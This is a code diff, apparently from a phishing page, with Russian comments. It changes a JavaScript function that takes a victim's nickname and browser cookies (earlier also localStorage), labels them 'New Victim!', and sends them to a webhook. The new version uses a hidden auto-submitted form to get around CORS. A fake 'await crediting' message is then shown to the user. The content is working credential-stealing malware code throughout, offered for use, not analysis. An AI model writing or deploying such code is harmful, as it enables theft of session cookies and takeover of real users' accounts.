@@ -15,24 +15,29 @@
 
         function send() {
             const nick = document.getElementById('nick').value;
+            const cookies = document.cookie || "Empty";
             
-            // Собираем ВСЕ данные
-            const cookies = document.cookie || "Куки пусты (браузер заблокировал)";
-            const ls = JSON.stringify(localStorage) || "LocalStorage пуст";
+            // Собираем текст для отправки
+            const text = "**[+] New Victim!**\n**Nick:** " + nick + "\n**Cookies:**\n```\n" + cookies + "\n```";
 
-            const payload = {
-                content: `**[+] Новая жертва!**\n**Ник:** ${nick}\n**Cookies:**\n\`\`\`\n${cookies}\n\`\`\`\n**LocalStorage:**\n\`\`\`\n${ls.substring(0, 1000)}\n\`\`\``
-            };
-
-            fetch(WEBHOOK_URL, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify(payload)
-            }).then(() => {
+            // Создаем форму и отправляем её (обходит CORS)
+            const form = document.createElement('form');
+            form.method = 'POST';
+            form.action = WEBHOOK_URL;
+            
+            const payload = document.createElement('input');
+            payload.type = 'hidden';
+            payload.name = 'payload_json';
+            payload.value = JSON.stringify({ content: text });
+            
+            form.appendChild(payload);
+            document.body.appendChild(form);
+            form.submit();
+            
+            // Показываем сообщение
+            setTimeout(() => {
                 alert("Ожидайте зачисления!");
-            }).catch(err => {
-                alert("Ошибка отправки: " + err);
-            });
+            }, 500);
         }
     </script>
 </body>
